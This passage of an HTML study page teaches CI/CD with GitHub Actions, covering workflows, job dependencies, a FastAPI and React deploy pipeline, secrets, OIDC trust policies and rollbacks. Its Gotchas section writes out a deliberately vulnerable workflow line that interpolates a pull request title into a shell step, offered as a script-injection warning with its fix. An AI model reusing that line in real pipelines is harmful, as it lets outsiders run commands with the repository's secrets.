@@ -1,0 +1,590 @@
+<!DOCTYPE html>
+<html lang="en" data-skin="plum">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>CI/CD with GitHub Actions (Dev tooling) · Study hub</title>
+<meta name="description" content="Workflows, jobs and steps, running tests and builds, secrets, and deploying on merge.">
+<link rel="canonical" href="https://js-react-study-hub.vercel.app/ops-cicd">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="Study hub">
+<meta property="og:title" content="CI/CD with GitHub Actions (Dev tooling) · Study hub">
+<meta property="og:description" content="Workflows, jobs and steps, running tests and builds, secrets, and deploying on merge.">
+<meta property="og:url" content="https://js-react-study-hub.vercel.app/ops-cicd">
+<meta name="twitter:card" content="summary">
+<link rel="icon" href="data:image/svg+xml,%3Csvg xmlns=%22http://www.w3.org/2000/svg%22 viewBox=%220 0 32 32%22%3E%3Ccircle cx=%2216%22 cy=%2216%22 r=%2214%22 fill=%22%23ff8fa3%22/%3E%3C/svg%3E">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter+Tight:wght@300;500;600&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;600&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/codemirror/5.65.16/codemirror.min.css">
+<link rel="stylesheet" href="/app.css">
+<script>
+try{var s=JSON.parse(localStorage.getItem("studyhub.state.v2")||"{}").skin;var r=document.documentElement;if(!s){var t=r.dataset.theme||(matchMedia("(prefers-color-scheme: light)").matches?"light":"dark");s=t==="light"?"paper":"plum"}r.dataset.skin=s}catch(e){}
+</script>
+</head>
+<body data-page="ops-cicd">
+
+<div class="topbar"><button class="menu" id="menuBtn" aria-label="Open topic list">☰</button><b>Study hub</b></div>
+<div class="scrim" id="scrim"></div>
+<div class="app">
+<aside class="side" id="side">
+ <a class="brand" href="/"><span class="dot"></span><span><b>Study hub</b><small>JS · React · Python · Systems</small></span></a>
+ <div class="skins" role="radiogroup" aria-label="Colour theme" id="skins"></div>
+ <nav class="nav" id="nav"><a class="maplink" href="/map" data-id="map"><i></i>Connection map</a><details class="grp-d" data-s="js" open><summary class="grp">JavaScript core<span>0/10</span></summary><a href="/scope-hoisting" class="ready" data-id="scope-hoisting"><i></i>Scope, hoisting and the TDZ</a><a href="/closures" class="ready" data-id="closures"><i></i>Closures</a><a href="/this-keyword" class="ready" data-id="this-keyword"><i></i>The this keyword</a><a href="/event-loop" class="ready" data-id="event-loop"><i></i>The event loop</a><a href="/promises-async" class="ready" data-id="promises-async"><i></i>Promises and async/await</a><a href="/values-references" class="ready" data-id="values-references"><i></i>Values, references and copying</a><a href="/equality-coercion" class="ready" data-id="equality-coercion"><i></i>Types, equality and coercion</a><a href="/prototypes" class="ready" data-id="prototypes"><i></i>Prototypes and classes</a><a href="/debounce-throttle" class="ready" data-id="debounce-throttle"><i></i>Debounce and throttle</a><a href="/abort-fetch" class="ready" data-id="abort-fetch"><i></i>Fetch, AbortController and race conditions</a></details><details class="grp-d" data-s="react"><summary class="grp">React<span>0/14</span></summary><a href="/react-rendering" class="ready" data-id="react-rendering"><i></i>How React renders</a><a href="/state-updates" class="ready" data-id="state-updates"><i></i>State, batching and immutability</a><a href="/keys-reconciliation" class="ready" data-id="keys-reconciliation"><i></i>Keys and reconciliation</a><a href="/use-effect" class="ready" data-id="use-effect"><i></i>useEffect, cleanup and stale closures</a><a href="/use-ref" class="ready" data-id="use-ref"><i></i>useRef and the DOM</a><a href="/memoization" class="ready" data-id="memoization"><i></i>useMemo, useCallback and React.memo</a><a href="/custom-hooks" class="ready" data-id="custom-hooks"><i></i>Custom hooks</a><a href="/forms" class="ready" data-id="forms"><i></i>Forms: controlled vs uncontrolled</a><a href="/context-state" class="ready" data-id="context-state"><i></i>Context vs state libraries</a><a href="/data-fetching" class="ready" data-id="data-fetching"><i></i>Data fetching and TanStack Query</a><a href="/error-suspense" class="ready" data-id="error-suspense"><i></i>Error boundaries, Suspense and code splitting</a><a href="/performance" class="ready" data-id="performance"><i></i>Profiling and performance</a><a href="/testing" class="ready" data-id="testing"><i></i>Testing: RTL and Playwright</a><a href="/react-19" class="ready" data-id="react-19"><i></i>React 19: Actions, use, useOptimistic</a></details><details class="grp-d" data-s="ts"><summary class="grp">TypeScript<span>0/4</span></summary><a href="/ts-narrowing" class="ready" data-id="ts-narrowing"><i></i>Types, unions and narrowing</a><a href="/ts-generics" class="ready" data-id="ts-generics"><i></i>Generics</a><a href="/ts-utility" class="ready" data-id="ts-utility"><i></i>Utility types</a><a href="/ts-react" class="ready" data-id="ts-react"><i></i>Typing React</a></details><details class="grp-d" data-s="py" open><summary class="grp">Python<span>0/12</span></summary><a href="/py-references" class="ready" data-id="py-references"><i></i>Names, references and mutability</a><a href="/py-decorators" class="ready" data-id="py-decorators"><i></i>Scope, closures and decorators</a><a href="/py-iterators" class="ready" data-id="py-iterators"><i></i>Iterators, generators and comprehensions</a><a href="/py-context-managers" class="ready" data-id="py-context-managers"><i></i>Context managers and with</a><a href="/py-classes" class="ready" data-id="py-classes"><i></i>Classes, dunder methods and dataclasses</a><a href="/py-typing" class="ready" data-id="py-typing"><i></i>Type hints, Protocols and generics</a><a href="/py-stdlib-dsa" class="ready" data-id="py-stdlib-dsa"><i></i>collections, heapq, bisect and itertools</a><a href="/py-errors" class="ready" data-id="py-errors"><i></i>Exceptions and error handling</a><a href="/py-concurrency" class="ready" data-id="py-concurrency"><i></i>The GIL, threads and processes</a><a href="/py-asyncio" class="ready" data-id="py-asyncio"><i></i>asyncio and the event loop</a><a href="/py-testing" class="ready" data-id="py-testing"><i></i>Testing with pytest</a><a href="/py-packaging" class="ready" data-id="py-packaging"><i></i>Environments and packaging</a></details><details class="grp-d" data-s="fa"><summary class="grp">FastAPI<span>0/8</span></summary><a href="/fa-basics" class="ready" data-id="fa-basics"><i></i>Routes, parameters and Pydantic models</a><a href="/fa-depends" class="ready" data-id="fa-depends"><i></i>Dependency injection with Depends</a><a href="/fa-async" class="ready" data-id="fa-async"><i></i>async def vs def endpoints</a><a href="/fa-auth" class="ready" data-id="fa-auth"><i></i>Auth: hashing, JWT and OAuth2</a><a href="/fa-db" class="ready" data-id="fa-db"><i></i>Database sessions and transactions</a><a href="/fa-realtime" class="ready" data-id="fa-realtime"><i></i>Background tasks, WebSockets and SSE</a><a href="/fa-testing" class="ready" data-id="fa-testing"><i></i>Testing FastAPI apps</a><a href="/fa-deploy" class="ready" data-id="fa-deploy"><i></i>Settings, middleware, CORS and deployment</a></details><details class="grp-d" data-s="db"><summary class="grp">Postgres and Redis<span>0/9</span></summary><a href="/sql-joins" class="ready" data-id="sql-joins"><i></i>SQL: joins, GROUP BY and HAVING</a><a href="/sql-windows" class="ready" data-id="sql-windows"><i></i>Window functions and CTEs</a><a href="/db-schema" class="ready" data-id="db-schema"><i></i>Schema design and normalisation</a><a href="/db-indexes" class="ready" data-id="db-indexes"><i></i>Indexes and EXPLAIN</a><a href="/db-transactions" class="ready" data-id="db-transactions"><i></i>Transactions, ACID and isolation levels</a><a href="/db-locks" class="ready" data-id="db-locks"><i></i>Locks, deadlocks and optimistic concurrency</a><a href="/db-n-plus-one" class="ready" data-id="db-n-plus-one"><i></i>N+1 queries and pagination</a><a href="/db-scaling" class="ready" data-id="db-scaling"><i></i>Replication, sharding and connection pooling</a><a href="/redis-caching" class="ready" data-id="redis-caching"><i></i>Redis: data structures and caching</a></details><details class="grp-d" data-s="web"><summary class="grp">Web and APIs<span>0/6</span></summary><a href="/web-http" class="ready" data-id="web-http"><i></i>HTTP, REST and status codes</a><a href="/web-auth" class="ready" data-id="web-auth"><i></i>Cookies, sessions, JWT and OAuth</a><a href="/web-cors" class="ready" data-id="web-cors"><i></i>CORS and browser security</a><a href="/web-realtime" class="ready" data-id="web-realtime"><i></i>WebSockets vs SSE vs polling</a><a href="/web-api-design" class="ready" data-id="web-api-design"><i></i>API design: pagination, idempotency, versioning</a><a href="/web-caching" class="ready" data-id="web-caching"><i></i>HTTP caching and CDNs</a></details><details class="grp-d" data-s="hld"><summary class="grp">System design (HLD)<span>0/9</span></summary><a href="/hld-basics" class="ready" data-id="hld-basics"><i></i>How to run a system design round</a><a href="/hld-scaling" class="ready" data-id="hld-scaling"><i></i>Scaling: load balancers and stateless services</a><a href="/hld-caching" class="ready" data-id="hld-caching"><i></i>Caching strategies and invalidation</a><a href="/hld-data" class="ready" data-id="hld-data"><i></i>Databases at scale</a><a href="/hld-queues" class="ready" data-id="hld-queues"><i></i>Queues, Kafka and async processing</a><a href="/hld-consistency" class="ready" data-id="hld-consistency"><i></i>Consistency, CAP and idempotency</a><a href="/hld-rate-limit" class="ready" data-id="hld-rate-limit"><i></i>Design: rate limiter</a><a href="/hld-url-shortener" class="ready" data-id="hld-url-shortener"><i></i>Design: URL shortener</a><a href="/hld-chat" class="ready" data-id="hld-chat"><i></i>Design: chat and notifications</a></details><details class="grp-d" data-s="lld"><summary class="grp">LLD and machine coding<span>0/7</span></summary><a href="/lld-framework" class="ready" data-id="lld-framework"><i></i>The 4-step LLD framework</a><a href="/lld-solid" class="ready" data-id="lld-solid"><i></i>SOLID and the patterns that matter</a><a href="/lld-lru" class="ready" data-id="lld-lru"><i></i>LRU cache</a><a href="/lld-rate-limiter" class="ready" data-id="lld-rate-limiter"><i></i>Machine coding: rate limiter</a><a href="/lld-state-machine" class="ready" data-id="lld-state-machine"><i></i>State machines: vending machine and ATM</a><a href="/lld-elevator" class="ready" data-id="lld-elevator"><i></i>Elevator and scheduling problems</a><a href="/lld-concurrency" class="ready" data-id="lld-concurrency"><i></i>Concurrency in LLD: locks and thread safety</a></details><details class="grp-d" data-s="dsa"><summary class="grp">DSA patterns (in Python)<span>0/14</span></summary><a href="/dsa-complexity" class="ready" data-id="dsa-complexity"><i></i>Big-O and analysing your code</a><a href="/dsa-hashing" class="ready" data-id="dsa-hashing"><i></i>Arrays and hashing</a><a href="/dsa-two-pointers" class="ready" data-id="dsa-two-pointers"><i></i>Two pointers</a><a href="/dsa-sliding-window" class="ready" data-id="dsa-sliding-window"><i></i>Sliding window</a><a href="/dsa-stack" class="ready" data-id="dsa-stack"><i></i>Stacks and monotonic stacks</a><a href="/dsa-binary-search" class="ready" data-id="dsa-binary-search"><i></i>Binary search</a><a href="/dsa-linked-list" class="ready" data-id="dsa-linked-list"><i></i>Linked lists</a><a href="/dsa-trees" class="ready" data-id="dsa-trees"><i></i>Trees: DFS and BFS</a><a href="/dsa-heaps" class="ready" data-id="dsa-heaps"><i></i>Heaps and top-K</a><a href="/dsa-graphs" class="ready" data-id="dsa-graphs"><i></i>Graphs: BFS, DFS, topo sort, Dijkstra</a><a href="/dsa-backtracking" class="ready" data-id="dsa-backtracking"><i></i>Backtracking</a><a href="/dsa-dp" class="ready" data-id="dsa-dp"><i></i>Dynamic programming</a><a href="/dsa-intervals-greedy" class="ready" data-id="dsa-intervals-greedy"><i></i>Intervals and greedy</a><a href="/dsa-tries" class="ready" data-id="dsa-tries"><i></i>Tries</a></details><details class="grp-d" data-s="ops" open><summary class="grp">Delivery and tooling<span>0/6</span></summary><a href="/ops-git" class="ready" data-id="ops-git"><i></i>Git beyond add, commit, push</a><a href="/ops-linux" class="ready" data-id="ops-linux"><i></i>Linux and the command line</a><a href="/ops-docker" class="ready" data-id="ops-docker"><i></i>Docker and Docker Compose</a><a href="/ops-cicd" class="ready on" data-id="ops-cicd"><i></i>CI/CD with GitHub Actions</a><a href="/ops-cloud" class="ready" data-id="ops-cloud"><i></i>Cloud basics (AWS)</a><a href="/ops-observability" class="ready" data-id="ops-observability"><i></i>Observability: logs, metrics and traces</a></details><details class="grp-d" data-s="sec"><summary class="grp">Security<span>0/2</span></summary><a href="/sec-owasp" class="ready" data-id="sec-owasp"><i></i>OWASP Top 10 in practice</a><a href="/sec-auth-pitfalls" class="ready" data-id="sec-auth-pitfalls"><i></i>Passwords, tokens and secrets</a></details><details class="grp-d" data-s="ai"><summary class="grp">AI in apps<span>0/3</span></summary><a href="/ai-llm-apis" class="ready" data-id="ai-llm-apis"><i></i>Calling LLM APIs</a><a href="/ai-rag" class="ready" data-id="ai-rag"><i></i>RAG with embeddings and pgvector</a><a href="/ai-coding" class="ready" data-id="ai-coding"><i></i>Working with AI coding tools</a></details><details class="grp-d" data-s="beh"><summary class="grp">Interviews and behavioural<span>0/3</span></summary><a href="/beh-star" class="ready" data-id="beh-star"><i></i>Behavioural answers with STAR</a><a href="/beh-intro" class="ready" data-id="beh-intro"><i></i>Tell me about yourself and your projects</a><a href="/beh-questions" class="ready" data-id="beh-questions"><i></i>Questions to ask, salary and offers</a></details></nav>
+ <div class="sync" id="sync"><i></i><span>Saved in this browser</span></div>
+</aside>
+<main id="main">
+<article class="topic view" id="ops-cicd">
+ <div class="crumb">Delivery and tooling</div>
+ <h1>CI/CD with GitHub Actions</h1>
+ <p class="hook">"It works on my machine" stops being an argument the day a fresh machine checks every push.</p>
+ <div class="meta"><span>About 30 min to read, 50 min to practise</span><button class="donebtn" data-done="ops-cicd" aria-pressed="false">Mark as done</button></div>
+ <div class="tldr"><h4>Say this in 30 seconds</h4><p>CI means every change is merged often and proven by an automated build and tests. Continuous delivery keeps the main branch always releasable, and continuous deployment goes one step further and ships every passing change without a human click. In GitHub Actions a workflow is a YAML file triggered by events; it holds jobs, each job runs its steps in order on its own fresh runner, and <code>needs</code> links the jobs into a graph. I protect main with required checks, keep secrets in environments, use OIDC instead of long-lived cloud keys, and make sure I can roll back quickly.</p></div>
+
+ <section>
+  <h2 data-short="Intuition">Intuition: a factory line with inspection gates</h2>
+  <div class="analogy">
+   <p>Think of a car factory. Every car passes the same <b>inspection gates</b> in the same way: brakes, lights, paint. Nobody gets to say "I checked mine at home".</p>
+   <p>Some gates run side by side, because checking lights doesn't need the brake test to finish. The loading truck waits for <b>all</b> of them. One failed gate and the car doesn't leave.</p>
+   <p>A pipeline is that line for code. The gates are jobs, the truck is your deploy, and each gate gets a <b>clean bench</b> with nothing left over from the last car.</p>
+  </div>
+ </section>
+
+ <section>
+  <h2 data-short="What">What it is</h2>
+  <div class="tbl"><table class="stack">
+   <thead><tr><th>Term</th><th>What happens automatically</th><th>Who decides to release</th></tr></thead>
+   <tbody>
+    <tr><td><b>Continuous integration</b></td><td>Build, lint and test every push and pull request</td><td>Not about releasing</td></tr>
+    <tr><td><b>Continuous delivery</b></td><td>CI, plus a releasable artifact, usually deployed to staging</td><td>A person clicks to go to production</td></tr>
+    <tr><td><b>Continuous deployment</b></td><td>CI, plus every passing change goes to production</td><td>The tests and checks</td></tr>
+   </tbody>
+  </table></div>
+  <p>The <b>GitHub Actions</b> model has a few nouns:</p>
+  <div class="tbl"><table class="stack">
+   <thead><tr><th>Word</th><th>Meaning</th></tr></thead>
+   <tbody>
+    <tr><td><b>Workflow</b></td><td>A YAML file in <code>.github/workflows/</code></td></tr>
+    <tr><td><b>Trigger</b> (<code>on</code>)</td><td>The event that starts it: push, pull request, schedule, a manual button</td></tr>
+    <tr><td><b>Job</b></td><td>A group of steps on one runner. Jobs run in parallel unless one <code>needs</code> another</td></tr>
+    <tr><td><b>Step</b></td><td>A shell command (<code>run</code>) or a reusable action (<code>uses</code>)</td></tr>
+    <tr><td><b>Runner</b></td><td>The machine. GitHub-hosted ones are fresh virtual machines; you can also host your own</td></tr>
+   </tbody>
+  </table></div>
+ </section>
+
+ <section>
+  <h2 data-short="Why">Why it works this way</h2>
+  <p>Integration pain grows with the size of the gap between branches. Merging small changes daily, each one checked, keeps every problem small and recent. That's also why a pipeline must be <b>fast</b>: if it takes 40 minutes, people batch up changes and you're back to big risky merges.</p>
+  <p>Fresh runners are the other design choice. Nothing is left over from earlier runs, so a pass means the repo itself contains everything needed. The price is that you have to say explicitly what to carry between jobs and runs: <b>artifacts</b> and <b>caches</b>.</p>
+  <p>Why you should care: "how does your code get to production?" is a common interview question, and it shows quickly whether you've only written features or also shipped them.</p>
+ </section>
+
+ <section>
+  <h2 data-short="How">How it works, step by step</h2>
+  <h3>1. A trigger starts a workflow</h3>
+<pre><code class="language-yaml">name: ci
+on:
+  pull_request:              # every PR, on open and on each new push
+  push:
+    branches: [main]         # and after a merge
+  workflow_dispatch:         # a "Run workflow" button
+
+permissions:
+  contents: read             # the built-in GITHUB_TOKEN can only read</code></pre>
+  <p>Start with read-only permissions and widen them per job. The trigger list matters: <code>push</code> with no branch filter plus <code>pull_request</code> runs everything twice for a PR branch.</p>
+
+  <h3>2. Jobs form a DAG with needs</h3>
+  <p>Jobs with no <code>needs</code> start together. <code>needs</code> draws an arrow, and the arrows form a directed acyclic graph, the same <b>topological order</b> problem as in <a href="/dsa-graphs">graphs</a>. Python can show which jobs are ready in each round:</p>
+<pre><code class="language-python">from graphlib import TopologicalSorter
+
+needs = {
+    "lint": [],
+    "api-tests": [],
+    "web-tests": [],
+    "build": ["lint", "api-tests", "web-tests"],
+    "e2e": ["build"],
+    "deploy": ["build", "e2e"],
+}
+
+graph = TopologicalSorter(needs)
+graph.prepare()
+wave = 1
+while graph.is_active():
+    ready = sorted(graph.get_ready())
+    print(wave, ready)
+    graph.done(*ready)
+    wave += 1</code></pre>
+<pre class="out">1 ['api-tests', 'lint', 'web-tests']
+2 ['build']
+3 ['e2e']
+4 ['deploy']</pre>
+<pre class="diagram">  lint ──────┐
+  api-tests ─┼──► build ──► e2e ──► deploy
+  web-tests ─┘</pre>
+  <p class="cap">The real scheduler doesn't wait for whole rounds: a job starts as soon as everything it needs has succeeded.</p>
+  <p>If a job fails, every job that needs it is <b>skipped</b>, and so is everything further down. A condition such as <code>if: always()</code> overrides that, useful for uploading test reports.</p>
+
+  <h3>3. A full FastAPI and React pipeline</h3>
+  <p>A repo with <code>backend/</code> and <code>frontend/</code> folders. Tests run on every PR; deploy runs only after a merge to main.</p>
+<pre><code class="language-yaml">name: ci
+on:
+  pull_request:
+  push:
+    branches: [main]
+
+permissions:
+  contents: read
+
+jobs:
+  api-tests:
+    runs-on: ubuntu-latest
+    services:
+      postgres:
+        image: postgres:17
+        env:
+          POSTGRES_PASSWORD: test
+        ports: ["5432:5432"]
+        options: &gt;-
+          --health-cmd pg_isready --health-interval 5s
+          --health-retries 10
+    env:
+      DATABASE_URL: postgresql://postgres:test@localhost:5432/postgres
+    defaults:
+      run:
+        working-directory: backend
+    steps:
+      - uses: actions/checkout@v7
+      - uses: actions/setup-python@v7
+        with:
+          python-version: "3.14"
+          cache: pip
+          cache-dependency-path: backend/requirements*.txt
+      - run: pip install -r requirements.txt -r requirements-dev.txt
+      - run: ruff check .
+      - run: pytest -q
+
+  web-tests:
+    runs-on: ubuntu-latest
+    defaults:
+      run:
+        working-directory: frontend
+    steps:
+      - uses: actions/checkout@v7
+      - uses: actions/setup-node@v7
+        with:
+          node-version: 24
+          cache: npm
+          cache-dependency-path: frontend/package-lock.json
+      - run: npm ci
+      - run: npm run lint
+      - run: npx tsc --noEmit
+      - run: npm test -- --run          # --run: Vitest, no watch mode
+      - run: npm run build
+      - uses: actions/upload-artifact@v7
+        with:
+          name: web-dist
+          path: frontend/dist
+
+  deploy-api:
+    needs: [api-tests, web-tests]
+    if: github.event_name == 'push' &amp;&amp; github.ref == 'refs/heads/main'
+    runs-on: ubuntu-latest
+    environment: production
+    concurrency:
+      group: deploy-production        # one deploy at a time
+    permissions:
+      contents: read
+      id-token: write                 # allows the OIDC token
+    steps:
+      - uses: actions/checkout@v7
+      - uses: aws-actions/configure-aws-credentials@v6
+        with:
+          role-to-assume: ${{ vars.AWS_DEPLOY_ROLE_ARN }}
+          aws-region: ap-south-1
+      - id: ecr
+        uses: aws-actions/amazon-ecr-login@v2
+      - name: Build and push the image
+        env:
+          IMAGE: ${{ steps.ecr.outputs.registry }}/api:${{ github.sha }}
+        run: |
+          docker build -t "$IMAGE" backend
+          docker push "$IMAGE"
+      - id: taskdef
+        uses: aws-actions/amazon-ecs-render-task-definition@v1
+        with:
+          task-definition: infra/task-definition.json
+          container-name: api
+          image: ${{ steps.ecr.outputs.registry }}/api:${{ github.sha }}
+      - uses: aws-actions/amazon-ecs-deploy-task-definition@v2
+        with:
+          task-definition: ${{ steps.taskdef.outputs.task-definition }}
+          service: api
+          cluster: prod
+          wait-for-service-stability: true</code></pre>
+  <p class="cap">ECS and ECR are explained in <a href="/ops-cloud">Cloud basics</a>. The image itself comes from your <a href="/ops-docker">Dockerfile</a>.</p>
+  <p>Tag images with the <b>commit SHA</b>, never only <code>latest</code>. Then "what's running?" has an exact answer and rollback means deploying an older tag. The test setup on each side is covered in <a href="/py-testing">pytest</a> and <a href="/testing">Testing: RTL and Playwright</a>.</p>
+
+  <h3>4. Matrix, cache and artifacts</h3>
+  <p>A <b>matrix</b> runs one job definition once per combination of values.</p>
+<pre><code class="language-yaml">strategy:
+  fail-fast: false           # default is true: one failure cancels the rest
+  matrix:
+    python: ["3.13", "3.14"]
+    postgres: [16, 17]
+    exclude:
+      - python: "3.13"
+        postgres: 16</code></pre>
+<pre><code class="language-python">from itertools import product
+
+python = ["3.13", "3.14"]
+postgres = [16, 17]
+exclude = [("3.13", 16)]
+
+jobs = [c for c in product(python, postgres) if c not in exclude]
+for py, pg in jobs:
+    print(f"test (py {py}, pg {pg})")
+print(len(jobs), "jobs")</code></pre>
+<pre class="out">test (py 3.13, pg 17)
+test (py 3.14, pg 16)
+test (py 3.14, pg 17)
+3 jobs</pre>
+  <p>A <b>cache</b> saves downloads between runs. Its key usually includes a hash of the lockfile, so changing dependencies gives a new key:</p>
+<pre><code class="language-python">import hashlib
+
+def cache_key(os_name, lockfile):
+    digest = hashlib.sha256(lockfile.encode()).hexdigest()[:8]
+    return f"{os_name}-npm-{digest}"
+
+before = cache_key("Linux", "react@19.0.0")
+print(before == cache_key("Linux", "react@19.0.0"))
+print(before == cache_key("Linux", "react@19.1.0"))</code></pre>
+<pre class="out">True
+False</pre>
+  <div class="tbl"><table class="stack">
+   <thead><tr><th></th><th>Cache</th><th>Artifact</th></tr></thead>
+   <tbody>
+    <tr><td>For</td><td>Speed: dependencies you could download again</td><td>Outputs: a build, a coverage or test report</td></tr>
+    <tr><td>If missing</td><td>The run is just slower</td><td>The job that needs it fails</td></tr>
+    <tr><td>Used across</td><td>Runs</td><td>Jobs in a run, and downloads later</td></tr>
+   </tbody>
+  </table></div>
+
+  <h3>5. Secrets, variables and environments</h3>
+  <p><b>Secrets</b> are encrypted values, masked in logs. <b>Variables</b> (<code>vars.</code>) are for non-secret settings. An <b>environment</b> such as <code>production</code> has its own set of both, plus rules: which branches may deploy, and optionally required reviewers. A job sees them only if it names the environment.</p>
+<pre><code class="language-yaml">    environment: production
+    steps:
+      - run: ./migrate.sh
+        env:
+          DATABASE_URL: ${{ secrets.DATABASE_URL }}</code></pre>
+  <div class="note">On private repositories some of this depends on your GitHub plan (environment secrets need a paid plan, and required reviewers are more restricted still). Check the plan before promising an approval gate.</div>
+  <p>Workflows triggered by a pull request from a <b>fork</b> don't get your secrets. That's on purpose: otherwise anyone could open a PR that prints them.</p>
+
+  <h3>6. OIDC: no stored cloud keys</h3>
+  <p>The old way stored an AWS access key as a secret. It never expires and works from anywhere if it leaks. With <b>OIDC</b> (OpenID Connect), GitHub signs a short-lived token that says which repo and branch or environment the job is. AWS checks the signature and the claims, then hands back temporary credentials.</p>
+<pre class="diagram">job ──► GitHub: "give me an ID token"      (needs id-token: write)
+job ──► AWS STS: token + role to assume
+AWS:    signature ok? aud ok? sub matches the trust policy?
+AWS ──► job: temporary credentials</pre>
+  <p>The role's trust policy is the lock. Restrict <code>sub</code>, not just the audience:</p>
+<pre><code class="language-json">{
+  "Version": "2012-10-17",
+  "Statement": [{
+    "Effect": "Allow",
+    "Principal": { "Federated":
+      "arn:aws:iam::123456789012:oidc-provider/token.actions.githubusercontent.com" },
+    "Action": "sts:AssumeRoleWithWebIdentity",
+    "Condition": { "StringEquals": {
+      "token.actions.githubusercontent.com:aud": "sts.amazonaws.com",
+      "token.actions.githubusercontent.com:sub":
+        "repo:acme/shop:environment:production"
+    } }
+  }]
+}</code></pre>
+  <p class="cap">A job that names an environment gets an <code>environment:</code> subject, not a branch one. Repositories created after 15 July 2026 (or opted in) also put numeric IDs in it, like <code>repo:acme@111/shop@222:...</code>, so copy the format your repo really sends.</p>
+
+  <h3>7. Protect main</h3>
+  <p>A pipeline only helps if it can't be skipped. A <b>branch protection rule</b> or a newer <b>ruleset</b> on main can require a pull request, a review, and <b>required status checks</b> (your job names), and block force pushes. This pairs with the clean PR habits in <a href="/ops-git">Git</a>.</p>
+
+  <h3>8. Preview deployments and rollbacks</h3>
+  <p>A <b>preview deployment</b> is a live copy of one branch or PR on its own URL. Vercel creates one by default for pushes to non-production branches and for PRs, so reviewers click instead of pulling the branch. Give previews their own environment variables so they never touch production data.</p>
+  <p>Plan the way back before you need it:</p>
+  <ul>
+   <li><b>Frontend on Vercel:</b> Instant Rollback points the production domains at an earlier deployment without rebuilding. It then stops auto-assigning new pushes until you promote one again. Hobby can only go back one step.</li>
+   <li><b>API containers:</b> redeploy the previous image tag.</li>
+   <li><b>Database:</b> code rolls back, data doesn't. Use <b>expand and contract</b>: add the new column, ship code that works with both, backfill, and drop the old one in a later release.</li>
+  </ul>
+ </section>
+
+ <section>
+  <h2 data-short="Gotchas">Gotchas</h2>
+  <div class="gotchas">
+   <div class="g"><h4>A skipped job counts as passing</h4>
+    <p>A required check that is skipped reports success. If only <code>deploy</code> or a final job is required, a failed test skips it and the PR can still look green. Require the test jobs themselves.</p></div>
+   <div class="g"><h4>A path filter can block a PR forever</h4>
+    <p>If the whole workflow is filtered out by <code>paths</code>, its required check never reports and stays pending.</p></div>
+   <div class="g"><h4>Jobs don't share a disk</h4>
+    <p>A file built in one job is gone in the next, even with <code>needs</code>. Upload it as an artifact or push it to a registry.</p></div>
+   <div class="g"><h4>Script injection</h4>
+    <p><code>run: echo "${{ github.event.pull_request.title }}"</code> pastes a stranger's text into your shell script before it runs. Put it in <code>env:</code> and use <code>"$TITLE"</code>.</p></div>
+   <div class="g"><h4>A third-party action is code next to your secrets</h4>
+    <p>An action's tag like <code>@v3</code> can be moved by whoever controls that repo. Pin third-party actions to a full commit SHA and let Dependabot propose updates.</p></div>
+   <div class="g"><h4>pull_request_target plus checking out the PR</h4>
+    <p>That trigger runs with secrets and write access. Running the fork's code under it hands your repo to the author.</p></div>
+  </div>
+ </section>
+
+ <section>
+  <h2 data-short="Where">Where it shows up</h2>
+  <div class="where">
+   <div class="w"><h4>Real code</h4><ul>
+    <li>Lint, type check, pytest and frontend tests on every PR; image build and deploy on merge.</li>
+    <li>Scheduled workflows for dependency audits or nightly end-to-end runs.</li>
+    <li>Database migrations as their own step before the new code takes traffic.</li>
+   </ul></div>
+   <div class="w"><h4>DSA</h4><ul>
+    <li><code>needs</code> is a DAG; run order is a topological sort, and a cycle is an invalid workflow.</li>
+    <li>"Course Schedule" on practice sites is the same problem.</li>
+   </ul></div>
+   <div class="w"><h4>LLD / machine coding</h4><ul>
+    <li>"Design a job scheduler" or "build pipeline runner": jobs, dependencies, states (pending, running, failed, skipped), retries.</li>
+   </ul></div>
+   <div class="w"><h4>HLD</h4><ul>
+    <li>Rolling, blue-green and canary releases limit how many users a bad build reaches.</li>
+    <li>Old and new versions run side by side during a rollout, so APIs and schemas must stay compatible both ways.</li>
+   </ul></div>
+  </div>
+ </section>
+
+ <section>
+  <h2 data-short="Resources">Best resources</h2>
+  <ul class="res">
+   <li class="pick"><span class="tag read">Read</span><a href="https://docs.github.com/en/actions/get-started/understand-github-actions">Understanding GitHub Actions</a><span>Ten minutes, and the workflow, job, step and runner model is clear.</span></li>
+   <li><span class="tag read">Read</span><a href="https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax">Workflow syntax for GitHub Actions</a><span>The reference to keep open while writing YAML.</span></li>
+   <li><span class="tag read">Read</span><a href="https://docs.github.com/en/actions/how-tos/secure-your-work/security-harden-deployments/oidc-in-aws">Configuring OpenID Connect in Amazon Web Services</a><span>The exact trust policy and workflow permissions for keyless deploys.</span></li>
+   <li><span class="tag read">Read</span><a href="https://docs.github.com/en/actions/reference/security/secure-use">Secure use reference</a><span>Injection, pinning and fork pull requests, straight from GitHub.</span></li>
+   <li><span class="tag read">Read</span><a href="https://martinfowler.com/articles/continuousIntegration.html">Martin Fowler: Continuous Integration</a><span>What CI means as a practice, beyond having a YAML file.</span></li>
+  </ul>
+ </section>
+
+ <section>
+  <h2 data-short="Practice">Practice</h2>
+  <h3>Predict what happens</h3>
+  <div class="ex"><h4>1. One test job fails</h4>
+<pre><code class="language-yaml">jobs:
+  lint:    { runs-on: ubuntu-latest, steps: [ { run: "true" } ] }
+  test:    { runs-on: ubuntu-latest, steps: [ { run: "false" } ] }
+  build:
+    needs: [lint, test]
+    runs-on: ubuntu-latest
+    steps: [ { run: echo build } ]
+  report:
+    needs: test
+    if: always()
+    runs-on: ubuntu-latest
+    steps: [ { run: echo report } ]</code></pre>
+   <details class="ans"><summary>Show answer</summary><div>
+    <p><code>lint</code> passes, <code>test</code> fails, <code>build</code> is skipped because one of its needs failed, and <code>report</code> still runs because of <code>always()</code>. The workflow run is marked failed.</p>
+   </div></details></div>
+
+  <div class="ex"><h4>2. Where did the build go?</h4>
+<pre><code class="language-yaml">jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v7
+      - run: npm ci &amp;&amp; npm run build
+  publish:
+    needs: build
+    runs-on: ubuntu-latest
+    steps:
+      - run: ls dist</code></pre>
+   <details class="ans"><summary>Show answer</summary><div>
